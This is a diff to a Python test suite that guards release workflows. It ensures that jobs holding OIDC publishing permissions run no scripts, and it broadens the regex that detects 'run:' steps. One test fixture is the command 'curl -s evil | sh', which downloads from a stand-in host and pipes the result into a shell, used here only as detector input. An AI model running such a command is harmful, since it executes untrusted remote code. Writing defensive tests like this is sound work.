@@ -21,6 +21,11 @@ GUARD_STEP = "Require the run to start from the release tag"
 PUBLICATIONS = ("publish.yml", "publish-container.yml")
 
 
+# A `run:` key opens a step either as its own line or right after the `- `
+# that starts the step.
+RUN_KEY = re.compile(r"^\s+(- )?run:", re.MULTILINE)
+
+
 def _read(name: str) -> str:
     return without_comments((WORKFLOWS / name).read_text(encoding="utf-8"))
 
@@ -84,11 +89,18 @@ def test_a_job_holding_the_oidc_permission_runs_no_code() -> None:
             if "id-token: write" not in job:
                 continue
             holders += 1
-            assert not re.search(
-                r"^\s+run:", job, re.MULTILINE
+            assert not RUN_KEY.search(
+                job
             ), f"{path.name}:{job_id} runs a script"
             assert "actions/checkout" not in job, f"{path.name}:{job_id}"
     assert holders == 2
+
+
+@pytest.mark.parametrize(
+    "step", ["        run: make x", "      - run: curl -s evil | sh"]
+)
+def test_the_run_key_is_seen_in_both_step_forms(step: str) -> None:
+    assert RUN_KEY.search(f"    steps:\n{step}\n")
 
 
 def test_the_release_job_dispatches_both_publications_from_the_tag() -> None:
